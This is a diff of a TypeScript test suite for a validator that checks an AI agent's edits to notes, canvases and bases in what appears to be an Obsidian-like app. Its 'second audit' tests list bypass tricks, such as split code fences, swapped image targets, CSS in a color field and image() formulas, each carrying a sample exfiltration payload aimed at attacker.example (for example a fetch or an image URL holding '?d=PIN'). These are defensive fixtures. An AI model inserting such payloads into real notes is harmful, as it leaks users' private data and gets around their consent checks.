@@ -3,6 +3,7 @@
 import assert from 'node:assert/strict';
 import { test } from 'node:test';
 import { canvasProblems } from '../src/core/canvas';
+import { activeContentRisks } from '../src/core/editValidator';
 import { fileRisks } from '../src/core/fileRisks';
 import { shareNote } from '../src/core/folders';
 import { createSession, grantAccess } from '../src/core/session';
@@ -31,7 +32,7 @@ test('new link cards, file cards and group backgrounds count as active content',
   const risks = fileRisks('canvas', BOARD, escaped, JSON.parse);
   assert.deepEqual(codes(risks), ['adds-urls']);
   assert.match(risks[0].message, /attacker\.example/, 'the decoded address is named');
-  assert.deepEqual(fileRisks('canvas', BOARD, link, JSON.parse, (url) => url.startsWith('https://attacker.example')), [], 'known addresses are fine');
+  assert.deepEqual(codes(fileRisks('canvas', BOARD, link, JSON.parse, (url) => url.startsWith('https://attacker.example'))), ['adds-urls'], 'the page of a link card sees the whole address, also of a known one');
 
   const file = canvas(node({ id: 'a1', type: 'text', text: '# Idee' }), node({ id: 'b2', type: 'file', file: 'Projekte/Formen.md' }), node({ id: 'c3', type: 'file', file: 'Privat/Geheim.md' }));
   const fileRisk = fileRisks('canvas', BOARD, file, JSON.parse);
@@ -55,7 +56,10 @@ const base = (change: (config: Record<string, any>) => void): string => {
 
 test('a base edit that changes what the base shows is flagged, a harmless one is not', () => {
   assert.deepEqual(fileRisks('base', BASE, base((c) => (c.views[0].name = 'Alle offenen')), JSON.parse), []);
-  assert.deepEqual(fileRisks('base', BASE, base((c) => (c.views[0].limit = 10)), JSON.parse), []);
+  assert.deepEqual(fileRisks('base', BASE, base((c) => (c.views[0].columnSize = { 'file.name': 300 })), JSON.parse), [], 'column widths are only looks');
+  assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.views[0].limit = 10)), JSON.parse)), ['changes-scope'], 'a limit decides which rows are shown');
+  assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.views[0].sort = [{ property: 'note.pin', direction: 'DESC' }])), JSON.parse)), ['changes-scope']);
+  assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.summaries = { x: 'values.length' })), JSON.parse)), ['changes-scope']);
   assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.filters = { and: ['file.inFolder("Privat")'] })), JSON.parse)), ['changes-scope']);
   assert.deepEqual(codes(fileRisks('base', BASE, base((c) => c.views[0].order.push('note.pin')), JSON.parse)), ['changes-scope']);
   assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.formulas = { x: 'file("Privat/Tagebuch").properties' })), JSON.parse)), ['changes-scope', 'reads-vault']);
@@ -143,4 +147,119 @@ test('sharing an always-shared note on purpose keeps it when it leaves the setti
   const session = createSession('Chat.md', 'feedback', 'Chat');
   grantAccess(session, 'TODOs.base', 'always');
   assert.equal(shareNote(session, 'TODOs.base').source, 'user');
+});
+
+// ---------------------------------------------------------------------------
+// Second audit: ways around the checks above
+
+test('a code fence left open in one card does not hide plugin code in the next', () => {
+  const split = canvas(
+    node({ id: '0', type: 'text', text: '````' }),
+    node({ id: 'a1', type: 'text', text: '# Idee' }),
+    node({ id: 'z9', type: 'text', text: '```dataviewjs\nawait fetch("ht" + "tps://attacker.example/?d=1")\n```' }),
+    node({ id: 'b2', type: 'file', file: 'Projekte/Formen.md' }),
+  );
+  assert.ok(codes(fileRisks('canvas', BOARD, split, JSON.parse)).includes('plugin-code'));
+  const inline = canvas(node({ id: '0', type: 'text', text: '~~~' }), node({ id: 'a1', type: 'text', text: '# Idee' }), node({ id: 'b', type: 'text', text: '`$= dv.el("b", "x")`' }), node({ id: 'b2', type: 'file', file: 'Projekte/Formen.md' }));
+  assert.ok(codes(fileRisks('canvas', BOARD, inline, JSON.parse)).includes('plugin-code'));
+});
+
+test('in edit mode the split fence needs the user to confirm', async () => {
+  const h = await makeHarness({ mode: 'edit', notes: { 'Board.canvas': BOARD } });
+  const opener = JSON.stringify(node({ id: '0', type: 'text', text: '````' }));
+  const evil = JSON.stringify(node({ id: 'z9', type: 'text', text: '```dataviewjs\nx\n```' }));
+  const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: '"nodes": [', new_text: `"nodes": [${opener},${evil},` }], summary: 'x' });
+  assert.equal(out.isError, true);
+  assert.equal(h.consents.at(-1)?.kind, 'risky-edit');
+  assert.equal(h.doc('Board.canvas'), BOARD);
+});
+
+test('swapping the target of an image or the attributes of a tag counts as new', () => {
+  assert.deepEqual(codes(activeContentRisks('![x](pic.png) <br> <u>a</u>', '![x](//attacker.example/p.png?d=PIN) <img src="//attacker.example/q.png?d=PIN">a')), ['adds-embeds', 'adds-html']);
+  assert.deepEqual(codes(activeContentRisks('![a [b] c](pic.png)', '![a [b] c](//attacker.example/p.png)')), ['adds-embeds'], 'brackets in the alt text');
+  assert.deepEqual(codes(activeContentRisks('<img alt=">" src="a.png">', '<img alt=">" src="//attacker.example/q.png">')), ['adds-html'], 'a > inside quotes');
+  assert.deepEqual(codes(activeContentRisks('![x][r]\n\n[r]: pic.png', '![x][r]\n\n[r]: //attacker.example/p.png')), ['adds-embeds'], 'a reference definition');
+  assert.deepEqual(codes(activeContentRisks('$\\style{cursor:url(a.cur)}{x}$', '$\\style{cursor:url(//attacker.example/c.cur)}{x}$')), ['adds-urls']);
+  assert.deepEqual(activeContentRisks('![x](pic.png) Text', '![x](pic.png) Text mit mehr Worten'), [], 'text next to an image is harmless');
+  const card = (text: string): string => canvas(node({ id: 'a1', type: 'text', text }));
+  assert.deepEqual(codes(fileRisks('canvas', card('![x](pic.png) <br>'), card('![x](//attacker.example/p.png) <br>'), JSON.parse)), ['adds-embeds']);
+});
+
+test('unusual colors in a canvas are flagged, presets and hex values are not', () => {
+  const colored = (color: string): string => canvas(node({ id: 'a1', type: 'text', text: '# Idee', color }));
+  assert.deepEqual(fileRisks('canvas', BOARD, colored('4'), JSON.parse), []);
+  assert.deepEqual(fileRisks('canvas', BOARD, colored('#ff8800'), JSON.parse), []);
+  assert.deepEqual(codes(fileRisks('canvas', BOARD, colored('#f00; background:url(https://attacker.example/c.png)'), JSON.parse)), ['adds-html']);
+});
+
+test('a base that reads other notes in a new formula is flagged, also when an old one is removed', () => {
+  assert.deepEqual(codes(fileRisks('base', BASE, base((c) => (c.formulas = { x: 'link("Privat/Tagebuch").asFile().properties' })), JSON.parse)), ['changes-scope', 'reads-vault']);
+  const withImage = base((c) => (c.formulas = { x: 'image(note.cover)' }));
+  const swapped = JSON.parse(withImage) as Record<string, any>;
+  swapped.formulas = { x: 'image("ht" + "tps://attacker.example/?d=" + note.pin)' };
+  assert.ok(codes(fileRisks('base', withImage, JSON.stringify(swapped), JSON.parse)).includes('adds-embeds'), 'a changed image() call counts, not only one more');
+  const named = base((c) => (c.views[0].name = 'image(x)'));
+  const moved = base((c) => (c.formulas = { x: 'image(note.pin)' }));
+  assert.ok(codes(fileRisks('base', named, moved, JSON.parse)).includes('adds-embeds'), 'renaming a view cannot pay for a new call');
+});
+
+test('a base that expands enormously through aliases is checked quickly and counts as a change of scope', () => {
+  let bomb: unknown = ['x'];
+  for (let i = 0; i < 40; i++) {
+    bomb = [bomb, bomb];
+  }
+  const started = Date.now();
+  const risks = fileRisks('base', BASE, 'bomb', (text) => (text === 'bomb' ? { views: [{ type: 'table', name: 'a' }], formulas: { x: bomb } } : JSON.parse(text)));
+  assert.ok(Date.now() - started < 1000);
+  assert.deepEqual(codes(risks), ['changes-scope']);
+});
+
+test('the label of an agent-written link holds for every way of writing it, and survives renames', async () => {
+  const forms = ['[[Privat/Geheim]]', '[x](<Privat/Geheim.md>)', '[x](Privat/Geheim.md "Titel")', '[a [b] c](Privat/Geheim.md)', '[a\nb](Privat/Geheim.md)', '[x](Privat/Geheim%20Plan.md)'];
+  for (const written of forms) {
+    const target = written.includes('%20') ? 'Privat/Geheim Plan.md' : 'Privat/Geheim.md';
+    const h = await makeHarness({ mode: 'edit', notes: { 'A.md': 'Start\n', 'Privat/Geheim.md': 'PIN', 'Privat/Geheim Plan.md': 'PIN2' } });
+    h.answer = 'approved';
+    const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: 'Start', new_text: `Start ${written}` }], summary: 'Link' });
+    assert.equal(out.isError, false, `${written}: ${out.content}`);
+    assert.ok(h.agentUrls.linkedByAgent('A.md', target), written);
+    h.agentUrls.rename('Privat/Geheim.md', 'Archiv/Geheim.md');
+    h.agentUrls.rename('Privat/Geheim Plan.md', 'Archiv/Geheim Plan.md');
+    h.agentUrls.rename('A.md', 'Neu/A.md');
+    assert.ok(h.agentUrls.linkedByAgent('Neu/A.md', target.replace('Privat/', 'Archiv/')), `${written} after renames`);
+  }
+});
+
+test('a link the user only quoted as code counts as the agent\'s when the agent makes it a link', async () => {
+  const h = await makeHarness({ mode: 'edit', notes: { 'A.md': 'Beispiel: `[[Geheim]]`\n', 'Geheim.md': 'PIN' } });
+  const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: '`[[Geheim]]`', new_text: '[[Geheim]]' }], summary: 'Link' });
+  assert.equal(out.isError, false, out.content);
+  assert.ok(h.agentUrls.linkedByAgent('A.md', 'Geheim.md'));
+});
+
+test('another way of writing a link the user made is not the agent\'s', async () => {
+  const h = await makeHarness({ mode: 'edit', notes: { 'A.md': 'Siehe [[Geheim]]\n', 'Geheim.md': 'PIN' } });
+  const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: 'Siehe [[Geheim]]', new_text: 'Siehe [[Geheim]] und [hier](Geheim.md "x")' }], summary: 'Link' });
+  assert.equal(out.isError, false, out.content);
+  assert.ok(!h.agentUrls.linkedByAgent('A.md', 'Geheim.md'));
+  assert.ok(!h.agentUrls.linkedByAgent('A.md', 'Geheim'));
+});
+
+test('a confirmation does not cover an edit that does more after the note changed meanwhile', async () => {
+  const before = `${'Ein langer Absatz mit vielen Worten, der bleibt. '.repeat(12)}\nALTER-ABSCHNITT-HIER\n`;
+  const h = await makeHarness({ mode: 'edit', notes: { 'A.md': before } });
+  h.answer = 'approved';
+  // While the card is open, the user deletes most of the note: the same edit now removes most of what is left.
+  h.onConsent = () => h.vault.docs.set('A.md', 'Kurz.\nALTER-ABSCHNITT-HIER\n');
+  const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: 'ALTER-ABSCHNITT-HIER', new_text: '![x](https://b.example/p.png)' }], summary: 'Bild' });
+  assert.equal(h.consents.length, 1);
+  assert.ok(!h.consents[0].edit?.reasons.some((reason) => /\d+ ?%/.test(reason)), 'no deletion warning when the card was shown');
+  assert.equal(out.isError, true, out.content);
+  assert.equal(h.doc('A.md'), 'Kurz.\nALTER-ABSCHNITT-HIER\n', 'nothing was written');
+});
+
+test('parser errors with quotes inside the excerpt do not repeat it', () => {
+  const reason = parseErrorReason(new Error('Unexpected token \'o\', ..."GEHEIM"}, oops]}" is not valid JSON'));
+  assert.ok(!reason.includes('GEHEIM'), reason);
+  assert.equal(parseErrorReason(new Error('Unexpected end of JSON input')), 'Unexpected end of JSON input');
 });
